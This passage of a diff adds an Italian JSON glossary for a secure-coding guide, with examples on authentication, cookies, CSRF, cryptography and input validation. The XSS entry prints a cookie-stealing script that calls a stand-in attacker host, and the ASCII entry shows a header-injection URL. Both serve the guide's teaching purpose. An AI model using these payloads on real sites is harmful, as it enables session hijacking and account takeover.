un'applicazione a fare e opera secondo il principio che \"qualsiasi azione non esplicitamente negata è consentita\". Per affrontare questa situazione, è necessario integrare alcuni elementi aggiuntivi nelle prime fasi del ciclo di vita del software. Questi nuovi elementi sono i <a href=\"#Security_Requirements\"><em>requisiti di sicurezza</em></a> e gli <a href=\"#Abuse_Case\"><em>abuse case</em></a>. Questa guida è pensata per aiutare a identificare i requisiti di sicurezza di alto livello e ad affrontare molti scenari di abuso comuni.</p> <p>È importante che i team di sviluppo web comprendano che i controlli lato client, come la validazione dell'input lato client, i campi nascosti e i controlli dell'interfaccia (ad es. menu a discesa e pulsanti di opzione), offrono scarso o nessun beneficio in termini di sicurezza. Un attaccante può usare strumenti come proxy web lato client (ad es. OWASP ZAP, Burp) o strumenti di cattura dei pacchetti di rete (ad es. WireShark) per analizzare il traffico dell'applicazione e inviare richieste appositamente costruite, aggirando completamente l'interfaccia. Inoltre, Flash, applet Java e altri oggetti lato client possono essere decompilati e analizzati alla ricerca di difetti.</p> <p>I difetti di sicurezza del software possono essere introdotti in qualsiasi fase del ciclo di vita dello sviluppo software, tra cui:</p> <ul> <li> <p>Mancata identificazione preventiva dei requisiti di sicurezza</p> </li> <li> <p>Creazione di progetti concettuali con errori di logica</p> </li> <li> <p>Uso di pratiche di codifica scadenti che introducono vulnerabilità tecniche</p> </li> <li> <p>Distribuzione impropria del software</p> </li> <li> <p>Introduzione di difetti durante la manutenzione o l'aggiornamento</p> </li> </ul> <p>Inoltre, è importante comprendere che le vulnerabilità del software possono avere un impatto che va oltre il software stesso. A seconda della natura del software, della vulnerabilità e dell'infrastruttura di supporto, gli impatti di uno sfruttamento riuscito possono includere la compromissione di uno o di tutti i seguenti elementi:</p> <ul> <li> <p>Il software e le informazioni ad esso associate</p> </li> <li> <p>I sistemi operativi dei server associati</p> </li> <li> <p>Il database di backend</p> </li> <li> <p>Altre applicazioni in un ambiente condiviso</p> </li> <li> <p>Il sistema dell'utente</p> </li> <li> <p>Altro software con cui l'utente interagisce</p> </li> </ul>"
+  },
+  {
+   "id": "appendix-b",
+   "letter": "B",
+   "nav": "Glossario",
+   "title": "Appendice B: Glossario",
+   "kind": "glossary",
+   "terms": [
+    {
+     "slug": "persistent-logins",
+     "name": "Accessi persistenti",
+     "html": "<p>Vietare gli accessi persistenti e imporre terminazioni periodiche della sessione, anche quando la sessione &egrave; attiva. In particolare per le applicazioni che supportano connessioni di rete avanzate o che si connettono a sistemi critici. I tempi di terminazione dovrebbero soddisfare i requisiti di business e l&rsquo;utente dovrebbe ricevere un preavviso sufficiente a mitigare gli impatti negativi</p>",
+     "match": [
+      "accessi persistenti",
+      "login persistenti",
+      "accesso persistente"
+     ]
+    },
+    {
+     "slug": "concurrent-logins",
+     "name": "Accessi simultanei",
+     "html": "<p>Lo stesso account con accesso effettuato da più posizioni contemporaneamente.</p><div class=\"ex\"><span class=\"exl\">Esempio</span>Un utente accede da un laptop e poi di nuovo da un altro paese. Opzioni della policy: rifiutare il secondo accesso, terminare la sessione più vecchia oppure avvisare l'utente &mdash; e registrarlo nel log.</div>",
+     "match": [
+      "accessi simultanei",
+      "accesso simultaneo",
+      "login simultane[io]",
+      "accessi concorrenti",
+      "concurrent logins?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "service-account",
+     "name": "Account di servizio",
+     "html": "<p>Un account non umano usato da un&rsquo;applicazione o da un job per accedere a un altro sistema.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><code>svc-reporting</code> ha accesso in sola lettura alle viste di reportistica, una password custodita in un vault, nessun accesso interattivo, e viene disabilitato quando il job viene dismesso.</div>",
+     "match": [
+      "account di servizio",
+      "account di servizi"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "threat-agent",
+     "name": "Agente di minaccia",
+     "html": "<p>Qualsiasi entit&agrave; che possa avere un impatto negativo sul sistema. Pu&ograve; essere un utente malintenzionato che vuole compromettere i controlli di sicurezza del sistema; tuttavia potrebbe anche trattarsi di un uso improprio accidentale del sistema o di una minaccia pi&ugrave; fisica come un incendio o un&rsquo;alluvione.</p>",
+     "match": [
+      "agent[ei] di minaccia"
+     ]
+    },
+    {
+     "slug": "safe-updates",
+     "name": "Aggiornamenti sicuri",
+     "html": "<p>Metodo di aggiornamento dell&rsquo;applicazione da fonti attendibili. Se l&rsquo;applicazione utilizza aggiornamenti automatici, usare firme crittografiche per il proprio codice e assicurarsi che i client di download verifichino tali firme. Usare canali cifrati per trasferire il codice dal server host</p>",
+     "match": [
+      "aggiornamenti sicuri",
+      "aggiornamento sicuro"
+     ]
+    },
+    {
+     "slug": "allow-list-deny-list",
+     "name": "Allow list / deny list",
+     "html": "<p>Due modi per decidere che cosa è valido. Una allow list (whitelist) indica ciò che è consentito e rifiuta tutto il resto; una deny list (blacklist) indica ciò che è vietato e accetta il resto. Le allow list sono molto più difficili da eludere.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>Allow list:  ^[A-Z]{2}$        # un codice paese: esattamente due lettere maiuscole\nDeny list:   reject \"&lt;\" and \"'\"  # non intercetta %3C, &amp;lt;, caratteri unicode simili...</code></pre></div>",
+     "match": [
+      "[\\\"“]?(?:allow|deny)[\\\"”]?(?: |-)list",
+      "allow-list",
+      "(?:white|black)list"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "ascii",
+     "name": "ASCII",
+     "html": "<p>Il set di caratteri a 7 bit (codici 0&ndash;127) usato dagli elementi del protocollo HTTP, come i nomi dei metodi e degli header.</p><div class=\"ex\"><span class=\"exl\">Esempio</span>Un valore di header contenente un'interruzione di riga (<code>%0d%0a</code>) non è testo ASCII semplice e può essere usato per iniettare header aggiuntivi (HTTP response splitting): <code>/go?next=/home%0d%0aSet-Cookie:%20admin=1</code>.</div>",
+     "match": [
+      "ASCII"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "cookie-attributes",
+     "name": "Attributi dei cookie",
+     "html": "<p>Flag su un cookie che limitano dove e come viene inviato o letto.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>Set-Cookie: sid=...; Secure; HttpOnly; SameSite=Lax; Domain=app.example.com; Path=/shop</code></pre><b>Secure</b>: solo tramite HTTPS. <b>HttpOnly</b>: invisibile a <code>document.cookie</code>, limitando il furto tramite XSS. <b>Domain/Path</b>: mantenerli il più restrittivi possibile. <b>SameSite</b>: limita l'invio cross-site.</div>",
+     "match": [
+      "attribut[oi] [\\\"“]secure[\\\"”]",
+      "attribut[oi] dei cookie",
+      "HttpOnly",
+      "cookies?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "authentication",
+     "name": "Autenticazione",
+     "html": "<p>Un insieme di controlli usati per verificare l'identità di un utente, o di un'altra entità, che interagisce con il software.</p><p>Le risposte di errore dell'autenticazione non dovrebbero indicare quale parte dei dati di autenticazione era errata. Ad esempio, invece di \"Nome utente non valido\" o \"Password non valida\", usare per entrambi semplicemente \"Nome utente e/o password non validi\". Le risposte di errore devono essere realmente identiche sia nella visualizzazione sia nel codice sorgente</p>",
+     "match": [
+      "autenticazion[ei]",
+      "autentic\\w+",
+      "authentication"
+     ]
+    },
+    {
+     "slug": "multi-factor-authentication-mfa",
+     "name": "Autenticazione a più fattori (MFA)",
+     "html": "<p>Un processo di autenticazione che richiede all&rsquo;utente di fornire pi&ugrave; tipi distinti di credenziali. Tipicamente si basa su qualcosa che:</p><ul> <li>possiede, ad esempio un telefono cellulare</li> <li>qualcosa che conosce, ad esempio un PIN</li> <li>qualcosa che &egrave;, ad esempio dati provenienti da un lettore biometrico</li> </ul>",
+     "match": [
+      "autenticazione a (?:più|multipli|molteplici) fattori(?: \\(MFA\\))?",
+      "autenticazione multi-?fattore",
+      "MFA"
+     ]
+    },
+    {
+     "slug": "sequential-authentication",
+     "name": "Autenticazione sequenziale",
+     "html": "<p>Quando i dati di autenticazione vengono richiesti in pagine successive invece di essere richiesti tutti insieme in un&rsquo;unica pagina.</p>",
+     "match": [
+      "autenticazione sequenziale"
+     ]
+    },
+    {
+     "slug": "autocomplete",
+     "name": "Autocompletamento",
+     "html": "<p>Una funzione del browser che memorizza e ricompila i valori dei moduli. Sui campi sensibili può lasciare dati sui computer condivisi.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>&lt;input name=\"card\" autocomplete=\"off\"&gt;\n&lt;input type=\"password\" autocomplete=\"new-password\"&gt;</code></pre></div>",
+     "match": [
+      "autocompletamento",
+      "completamento automatico",
+      "auto-?complete"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "authorization",
+     "name": "Autorizzazione",
+     "html": "<p>Decidere che cosa un utente o un sistema già identificato è autorizzato a fare. È una questione distinta dall'autenticazione (\"chi sei?\"): l'autorizzazione chiede \"ti è permesso fare questo?\" e deve essere verificata sul server per ogni richiesta.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>Alice effettua l'accesso           -> l'autenticazione riesce\nGET /admin/users                  -> 403 Forbidden (il suo ruolo è \"customer\")\nGET /invoices/1043 (non sua)      -> 403 Forbidden (l'oggetto appartiene a qualcun altro)</code></pre>\"Non autorizzato\" in questo senso significa \"non consentito\", ad esempio un'azione di un utente a cui è stato revocato l'accesso.</div>",
+     "match": [
+      "(?:non )?autorizz\\w+",
+      "(?:un)?authori[sz]\\w*"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "buffer-overflow",
+     "name": "Buffer overflow",
+     "html": "<p>Scrivere in un'area di memoria di dimensione fissa più dati di quanti ne possa contenere, corrompendo la memoria adiacente e consentendo potenzialmente l'esecuzione di codice.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>char buf[8];\nstrcpy(buf, \"AAAAAAAAAAAA\");            // 13 byte in 8: overflow\nsnprintf(buf, sizeof buf, \"%s\", in); // con limite</code></pre></div>",
+     "match": [
+      "buffer overflows?",
+      "overflow del buffer",
+      "overflow dei buffer",
+      "limiti del buffer",
+      "confini del buffer",
+      "buffer",
+      "overflow"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "client-side-caching",
+     "name": "Caching lato client",
+     "html": "<p>I browser e i proxy conservano copie delle pagine. Per le pagine sensibili ciò significa che i dati possono restare su un computer condiviso dopo il logout.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>Cache-Control: no-store\nPragma: no-cache</code></pre></div>",
+     "match": [
+      "caching lato client",
+      "cache lato client",
+      "memorizzazione nella cache lato client",
+      "client side caching"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "canonicalize",
+     "name": "Canonicalizzare",
+     "html": "<p>Ridurre le varie codifiche e rappresentazioni dei dati a un'unica forma semplice.</p>",
+     "match": [
+      "canonicaliz\\w+",
+      "canonicalizzazion[ei]",
+      "canonicalizzar\\w+",
+      "canonicalizz\\w+",
+      "canonicalize(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "hazardous-character",
+     "name": "Carattere pericoloso",
+     "html": "<p>Qualsiasi carattere o rappresentazione codificata di un carattere che può influire sul funzionamento previsto dell'applicazione o del sistema associato venendo interpretato con un significato speciale, al di fuori dell'uso previsto del carattere. Questi caratteri possono essere usati per:</p><ul> <li>Alterare la struttura del codice o delle istruzioni esistenti</li> <li>Inserire nuovo codice non previsto</li> <li>Alterare i percorsi</li> <li>Causare esiti inattesi da funzioni o routine del programma</li> <li>Causare condizioni di errore</li> <li>Compromettere applicazioni o sistemi a valle</li> </ul><p>Se è necessario consentire come input caratteri potenzialmente pericolosi, assicurarsi di implementare controlli aggiuntivi come la codifica dell'output, API sicure specifiche per il compito e la valutazione dell'utilizzo di quei dati in tutta l'applicazione . Esempi di caratteri pericolosi comuni includono:</p><blockquote> <p>&lt; &gt; \" ' % ( ) &amp; + \\ \\' \\\"</p> </blockquote><ul> <li>Verificare la presenza di caratteri di nuova riga (%0d, %0a, \\r, \\n)</li> <li>Verificare la presenza di caratteri di alterazione del percorso \"dot-dot-slash\" (../ o ..\\). Nei casi in cui sia supportata la codifica del set di caratteri esteso UTF-8, gestire rappresentazioni alternative come: %c0%ae%c0%ae/</li> </ul>",
+     "match": [
+      "caratter[ei] pericolos[oi]",
+      "carattere pericoloso",
+      "hazardous character(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "abuse-case",
+     "name": "Caso di abuso",
+     "html": "<p>Descrive gli usi impropri, intenzionali e non intenzionali, del software. I casi di abuso dovrebbero mettere in discussione le assunzioni alla base della progettazione del sistema.</p>",
+     "match": [
+      "cas[oi] di abuso",
+      "abuse cases?"
+     ]
+    },
+    {
+     "slug": "intermediate-certificates",
+     "name": "Certificati intermedi",
+     "html": "<p>Certificati che si trovano tra il certificato del proprio server e la radice attendibile. Il server deve inviarli in modo che i client possano costruire la catena.</p><div class=\"ex\"><span class=\"exl\">Esempio</span>Un certificato intermedio mancante provoca errori come \"unable to get local issuer certificate\" in alcuni client, mentre i browser che lo avevano nella cache sembrano funzionare correttamente.</div>",
+     "match": [
+      "certificat[oi] intermed\\w+",
+      "intermediate certificates"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "checksum",
+     "name": "Checksum",
+     "html": "<p>Un breve valore calcolato a partire dai dati in modo che qualsiasi modifica possa essere rilevata. Gli hash crittografici producono checksum robusti.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>$ sha256sum app.jar\n$ npm ci        # verifica gli hash \"integrity\" registrati in package-lock.json</code></pre></div>",
+     "match": [
+      "checksum",
+      "somm[ae] di controllo",
+      "codic[ei] di controllo"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "chroot",
+     "name": "chroot",
+     "html": "<p>Un meccanismo UNIX che fa apparire una directory come la radice del file system per un processo, confinandolo in quel sottoalbero.</p><div class=\"ex\"><span class=\"exl\">Esempio</span>Dopo <code>chroot /var/uploads</code> un processo vede <code>/</code> come la cartella degli upload e non può aprire <code>/etc/passwd</code>.</div>",
+     "match": [
+      "chroot(?:ed)?",
+      "chroot(?:at[oaie])?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "encryption",
+     "name": "Cifratura",
+     "html": "<p>Trasformazione reversibile dei dati con una chiave, in modo che solo i possessori della chiave possano leggerli. Da contrapporre all'hashing, che non può essere invertito.</p><div class=\"ex\"><span class=\"exl\">Esempio</span>Dati a riposo: AES-256-GCM sulla colonna che contiene i codici identificativi nazionali. Dati in transito: TLS. Perdere la chiave significa perdere i dati, quindi la gestione delle chiavi conta quanto l'algoritmo.</div>",
+     "match": [
+      "cifratur[ae]",
+      "cifrar\\w+",
+      "cifrat\\w+",
+      "cifr\\w+",
+      "encrypt\\w*"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "managed-unmanaged-code",
+     "name": "Codice gestito / non gestito",
+     "html": "<p>Il codice gestito viene eseguito in un runtime (Java, C#, Python) che si occupa della memoria e del controllo dei limiti. Il codice non gestito (C, C++) lascia questo compito al programmatore.</p><div class=\"ex\"><span class=\"exl\">Esempio</span>Leggere l&rsquo;indice 10 di un array di 4 elementi genera un&rsquo;eccezione in Java; in C legge o sovrascrive silenziosamente la memoria. Preferire la libreria gestita e ben collaudata alla scrittura di nuovo codice non gestito per attivit&agrave; comuni.</div>",
+     "match": [
+      "codice non gestito",
+      "codice gestito"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "html-eentity-encode",
+     "name": "Codifica a entità HTML",
+     "html": "<p>Il processo di sostituzione di determinati caratteri ASCII con i loro equivalenti in entità HTML. Ad esempio, la codifica sostituirebbe il carattere minore di \"&lt;\" con l'equivalente HTML \"&lt;\". Le entità HTML sono 'inerti' nella maggior parte degli interpreti, in particolare nei browser, e questo può mitigare alcuni attacchi lato client.</p>",
+     "match": [
+      "codific[ah]e? (?:a|con|in) entità HTML",
+      "codific[ah]e? delle entità HTML",
+      "entità HTML",
+      "HTML eEntity encode(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "contextual-output-encoding",
+     "name": "Codifica contestuale dell'output",
+     "html": "<p>Codificare i dati in output in base a come saranno utilizzati dall'applicazione. I metodi specifici variano a seconda dell'uso dei dati in output. Se i dati devono essere inclusi nella risposta al client, tenere conto di scenari di inclusione come: il corpo di un documento HTML, un attributo HTML, all'interno di JavaScript, all'interno di un CSS o in un URL. Occorre inoltre considerare altri casi d'uso come query SQL, XML e LDAP. Valutare la codifica a entità HTML, ma può non funzionare in tutti i casi.</p>",
+     "match": [
+      "codific[ah]e? contestual[ei] dell'output",
+      "codific[ah]e? dell'output contestual[ei]",
+      "codific[ah]e? contestual[ei]",
+      "contextual output encoding"
+     ]
+    },
+    {
+     "slug": "output-encoding",
+     "name": "Codifica dell'output",
+     "html": "<p>Un insieme di controlli che riguardano l&rsquo;uso della codifica per garantire che i dati restituiti in output dall&rsquo;applicazione siano sicuri.</p>",
+     "match": [
+      "codifica (?:contestuale )?dell[’']output",
+      "codificare (?:in modo contestuale )?l[’']output"
+     ]
+    },
+    {
+     "slug": "password-complexity",
+     "name": "Complessità delle password",
+     "html": "<p>Requisiti di complessit&agrave; delle password stabiliti da policy o normativa. Le credenziali di autenticazione dovrebbero essere sufficienti a resistere agli attacchi tipici delle minacce presenti nell&rsquo;ambiente di produzione (ad es. richiedendo l&rsquo;uso di caratteri alfabetici oltre a numerici e/o speciali).</p>",
+     "match": [
+      "complessità delle password",
+      "complessità della password",
+      "requisiti di complessità"
+     ]
+    },
+    {
+     "slug": "system-configuration",
+     "name": "Configurazione del sistema",
+     "html": "<p>Un insieme di controlli che contribuiscono a garantire che i componenti dell&rsquo;infrastruttura che supportano il software siano distribuiti in modo sicuro.</p>",
+     "match": [
+      "configurazione del sistema"
+     ]
+    },
+    {
+     "slug": "trust-boundaries",
+     "name": "Confini di attendibilità",
+     "html": "<p>Tipicamente un confine di attendibilit&agrave; comprende i componenti del sistema sotto il proprio controllo diretto. Tutte le connessioni e i dati provenienti da sistemi al di fuori del proprio controllo diretto, inclusi tutti i client e i sistemi gestiti da altre parti, dovrebbero essere considerati non attendibili e validati al confine prima di consentire ulteriori interazioni con il sistema.</p>",
+     "match": [
+      "confin[ei] di attendibilità",
+      "confin[ei] di fiducia"
+     ]
+    },
+    {
+     "slug": "security-controls",
+     "name": "Controlli di sicurezza",
+     "html": "<p>Un&rsquo;azione che mitiga una potenziale vulnerabilit&agrave; e contribuisce a garantire che il software si comporti solo nel modo previsto.</p>",
+     "match": [
+      "controlli di sicurezza",
+      "controllo di sicurezza"
+     ]
+    },
+    {
+     "slug": "access-control",
+     "name": "Controllo degli accessi",
+     "html": "<p>Un insieme di controlli che concedono o negano a un utente, o a un'altra entità, l'accesso a una risorsa di sistema. Di norma si basa su ruoli gerarchici e su privilegi individuali all'interno di un ruolo, ma comprende anche le interazioni da sistema a sistema.</p>",
+     "match": [
+      "controll[oi] degli accessi",
+      "controll[oi] dell'accesso",
+      "controll[oi] di accesso",
+      "controll[oi] d'accesso",
+      "access control"
+     ]
+    },
+    {
+     "slug": "cryptography",
+     "name": "Crittografia",
+     "html": "<p>Proteggere i dati con algoritmi di base matematica: cifratura, hashing, firme digitali e generazione sicura di numeri casuali. \"Crittograficamente robusto\" significa che un attaccante non può realisticamente indovinare, prevedere o invertire il risultato.</p><div class=\"ex\"><span class=\"exl\">Esempio</span>Cifrare un numero di carta memorizzato con AES-256-GCM da una libreria verificata &mdash; mai con uno schema inventato come lo XOR o un \"custom scrambler\". Generare i token con <code>secrets.token_urlsafe(32)</code> (Python) o <code>crypto.randomBytes(32)</code> (Node.js), non con <code>Math.random()</code>.</div>",
+     "match": [
+      "crittograf\\w+",
+      "crittografic\\w+",
+      "cryptograph\\w*"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "cross-site-request-forgery-csrf",
+     "name": "Cross Site Request Forgery (CSRF)",
+     "html": "<p>Un sito web o un'applicazione esterna costringe un client a effettuare una richiesta non voluta verso un'altra applicazione con cui il client ha una sessione attiva. Le applicazioni sono vulnerabili quando usano URL e parametri noti o prevedibili e quando il browser trasmette automaticamente tutte le informazioni di sessione necessarie a ogni richiesta verso l'applicazione vulnerabile.</p>",
+     "match": [
+      "token o parametri casual[ei] robust\\w+",
+      "Cross[- ]Site Request Forgery \\(CSRF\\)",
+      "Cross[- ]Site Request Forgery",
+      "token casual[ei] robust\\w+",
+      "token robust\\w+",
+      "token casual\\w+ forti",
+      "CSRF"
+     ]
+    },
+    {
+     "slug": "cross-site-scripting-xss",
+     "name": "Cross-site scripting (XSS)",
+     "html": "<p>Iniettare script in una pagina visualizzata da altri utenti, di solito perché dati non attendibili sono stati restituiti in output senza codifica.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>Commento pubblicato:  &lt;script&gt;fetch(\"//evil.example/?c=\"+document.cookie)&lt;/script&gt;\nReso senza codifica   -&gt; viene eseguito nel browser di ogni lettore\nCodificato            -&gt; mostrato in modo innocuo come &amp;lt;script&amp;gt;...</code></pre>Difese: codifica contestuale dell'output, cookie <code>HttpOnly</code>, una Content-Security-Policy.</div>",
+     "match": [],
+     "extended": true
+    },
+    {
+     "slug": "log-event-data",
+     "name": "Dati degli eventi di log",
+     "html": "<p>Dovrebbe includere quanto segue:</p><ol> <li>Marca temporale proveniente da un componente di sistema attendibile</li> <li>Livello di gravit&agrave; di ciascun evento</li> <li>Etichettatura degli eventi rilevanti per la sicurezza, se sono mescolati ad altre voci di log</li> <li>Identit&agrave; dell&rsquo;account/utente che ha causato l&rsquo;evento</li> <li>Indirizzo IP di origine associato alla richiesta</li> <li>Esito dell&rsquo;evento (successo o fallimento)</li> <li>Descrizione dell&rsquo;evento</li> </ol><p>Implementare il monitoraggio per identificare attacchi contro pi&ugrave; account utente che utilizzano la stessa password. Questo schema di attacco viene usato per aggirare i blocchi standard, quando gli ID utente possono essere raccolti o indovinati.</p>",
+     "match": [
+      "dati degli eventi di log",
+      "dati dell’evento di log",
+      "dati di eventi di log"
+     ]
+    },
+    {
+     "slug": "state-data",
+     "name": "Dati di stato",
+     "html": "<p>Quando dati o parametri vengono usati, dall&rsquo;applicazione o dal server, per emulare una connessione persistente o tracciare lo stato di un client lungo un processo o una transazione a pi&ugrave; richieste.</p>",
+     "match": [
+      "dati di stato"
+     ]
+    },
+    {
+     "slug": "client-provided-data",
+     "name": "Dati forniti dal client",
+     "html": "<p>Ogni valore che ha origine lato client e raggiunge il server: campi dei moduli, query string, cookie, header HTTP, campi nascosti, file caricati e dati prodotti dal codice lato client. Il client è fuori dal proprio controllo, quindi tutti questi dati sono non attendibili e devono essere validati sul server, anche i valori generati o già controllati dalla propria pagina o dal proprio JavaScript.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>&lt;input type=\"hidden\" name=\"price\" value=\"49.00\"&gt;\n\nUn attaccante modifica il valore in 0.01 e invia il modulo.\nSoluzione: non prendere mai il prezzo dalla richiesta; recuperarlo sul server tramite l'id del prodotto.\n\nSono dati forniti dal client anche: Cookie: role=user  (modificato in role=admin), User-Agent, Referer, Content-Length, il nome del file di un upload.</code></pre></div>",
+     "match": [
+      "dati forniti dal client",
+      "dati provenienti dal client",
+      "dati inviati dal client",
+      "dati del client",
+      "client[- ]provided data",
+      "client provided"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "account-disabling",
+     "name": "Disabilitazione dell'account",
+     "html": "<p>Disabilitazione dell'account dopo un numero stabilito di tentativi di accesso non validi (ad esempio, cinque tentativi sono un valore comune). L'account deve restare disabilitato per un periodo sufficiente a scoraggiare i tentativi di indovinare le credenziali con la forza bruta, ma non così lungo da consentire un attacco di tipo denial-of-service</p>",
+     "match": [
+      "disabilitazion[ei] dell'account",
+      "disabilitar[ei] l'account",
+      "disabilitazion[ei] degli account",
+      "account disabling"
+     ]
+    },
+    {
+     "slug": "availability",
+     "name": "Disponibilità",
+     "html": "<p>Una misura dell'accessibilità e dell'usabilità di un sistema.</p>",
+     "match": [
+      "disponibilità",
+      "availability"
+     ]
+    },
+    {
+     "slug": "directory-listing",
+     "name": "Elenco del contenuto delle directory",
+     "html": "<p>Una funzione del web server che mostra il contenuto di una cartella quando non esiste una pagina indice.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>Apache:  Options -Indexes\nnginx:   autoindex off;</code></pre>Con l'elenco attivo, visitare <code>/uploads/</code> rivela il nome di ogni file.</div>",
+     "match": [
+      "elenc[oi] (?:del contenuto )?(?:delle|della|di) director(?:y|ies)",
+      "directory listings?",
+      "directory browsing",
+      "listing delle directory"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "privilege-elevation",
+     "name": "Elevazione dei privilegi",
+     "html": "<p>Eseguire codice con diritti superiori al normale. Se &egrave; inevitabile, mantenere i diritti aggiuntivi per il minor tempo possibile.</p><div class=\"ex\"><span class=\"exl\">Esempio</span>Un programma si associa alla porta 443 come root, poi passa immediatamente a un utente senza privilegi con <code>setuid()</code> prima di gestire qualsiasi richiesta.</div>",
+     "match": [
+      "privilegi elevati",
+      "elevazione (?:dei|di) privilegi",
+      "aumentare i privilegi"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "calculation-errors",
+     "name": "Errori di calcolo",
+     "html": "<p>Evitare gli errori di calcolo comprendendo la rappresentazione sottostante del proprio linguaggio di programmazione e il modo in cui interagisce con il calcolo numerico. Prestare particolare attenzione alle discrepanze di dimensione in byte, alla precisione, alla distinzione tra valori con segno e senza segno, al troncamento, alla conversione e al casting tra tipi, ai calcoli \"not-a-number\" e al modo in cui il linguaggio gestisce i numeri troppo grandi o troppo piccoli per la sua rappresentazione sottostante</p>",
+     "match": [
+      "errori di calcolo",
+      "errore di calcolo",
+      "calculation errors?"
+     ]
+    },
+    {
+     "slug": "exploit",
+     "name": "Exploit",
+     "html": "<p>Sfruttare una vulnerabilità. In genere si tratta di un'azione intenzionale progettata per compromettere i controlli di sicurezza del software facendo leva su una vulnerabilità.</p>",
+     "match": [
+      "exploit\\w*",
+      "sfruttar\\w+",
+      "sfruttament[oi]"
+     ]
+    },
+    {
+     "slug": "fail-securely",
+     "name": "Fallire in modo sicuro",
+     "html": "<p>Quando un controllo si interrompe o non riesce a decidere, l'esito deve essere quello sicuro (di solito \"nega\"), non \"consenti\".</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>allowed = False\ntry:\n    allowed = authz_service.check(user, resource)\nexcept Exception:\n    log.error(\"authz unavailable\")   # resta negato</code></pre></div>",
+     "match": [
+      "fallire in modo sicuro",
+      "falliscono in modo sicuro",
+      "fallisc\\w+ in modo sicuro",
+      "fall\\w+ in modo sicuro",
+      "fail(?:s)? securely"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "fips-140-2",
+     "name": "FIPS 140-2",
+     "html": "<p>Uno standard del governo degli Stati Uniti che convalida i moduli crittografici. FIPS 140-3 è il suo successore; \"uno standard equivalente\" indica qualsiasi schema di convalida comparabile.</p><div class=\"ex\"><span class=\"exl\">Esempio</span>Scegliere una libreria o un provider il cui modulo abbia un certificato convalidato elencato nel database CMVP del NIST (ad esempio un provider OpenSSL convalidato FIPS) invece di crittografia sviluppata in proprio.</div>",
+     "match": [
+      "FIPS 140-2"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "application-logic-flow",
+     "name": "Flusso logico dell'applicazione",
+     "html": "<p>La sequenza di passaggi che un processo di business deve seguire. L'ordine deve essere imposto dal server, non dal client.</p><div class=\"ex\"><span class=\"exl\">Esempio</span>Un negozio online non deve consentire a un client di richiamare \"conferma pagamento\" senza un ordine pagato, né di saltare un passaggio di approvazione richiedendo direttamente l'URL finale. Memorizzare lo stato lato server e verificarlo a ogni passaggio.</div>",
+     "match": [
+      "fluss[oi] logic[oi] dell'applicazione",
+      "logica applicativa",
+      "application logic flows?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "untrusted-sources",
+     "name": "Fonti non attendibili",
+     "html": "<p>Qualsiasi origine di dati che si trova al di fuori del proprio confine di attendibilit&agrave; o che non si controlla completamente. Tutto ci&ograve; che proviene da una fonte non attendibile deve essere validato prima dell&rsquo;uso &mdash; e \"non attendibile\" &egrave; un concetto pi&ugrave; ampio di \"l&rsquo;utente\".</p><div class=\"ex\"><span class=\"exl\">Esempio</span><b>Attendibili:</b> costanti nel proprio codice. <b>Non attendibili:</b> campi di form, query string, cookie, header HTTP, file caricati, dati riletti da un database o da una coda di messaggi, risposte di API di terze parti e valori che arrivano tramite reindirizzamenti.</div>",
+     "match": [
+      "font[ei] non attendibil[ei]",
+      "dat[oi] non attendibil[ei]",
+      "non attendibil[ei]"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "garbage-collection",
+     "name": "Garbage collection",
+     "html": "<p>Il recupero automatico della memoria inutilizzata da parte del runtime. Non garantisce quando viene eseguito e non rilascia tempestivamente file, socket o connessioni al database.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>Python:  with open(path) as f:   ...      # chiuso alla fine del blocco\nJava:    try (var in = Files.newInputStream(p)) { ... }</code></pre></div>",
+     "match": [
+      "garbage collection",
+      "garbage collector"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "random-number-generator",
+     "name": "Generatore di numeri casuali",
+     "html": "<p>Per scopi di sicurezza si deve usare un generatore di numeri casuali crittograficamente sicuro (CSPRNG): una sorgente il cui output non pu&ograve; essere previsto nemmeno conoscendo l&rsquo;output precedente.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>OK:     secrets.token_hex(16)     crypto.randomUUID()     SecureRandom.getInstanceStrong()\nERRATO: random.random()          Math.random()            ID basati sul tempo o sequenziali</code></pre></div>",
+     "match": [
+      "generatore di numeri casuali",
+      "(?:numer[oi]|nomi di file|GUID|stringh[ae]) casual[ei]"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "error-handling-and-logging",
+     "name": "Gestione degli errori e registrazione (log)",
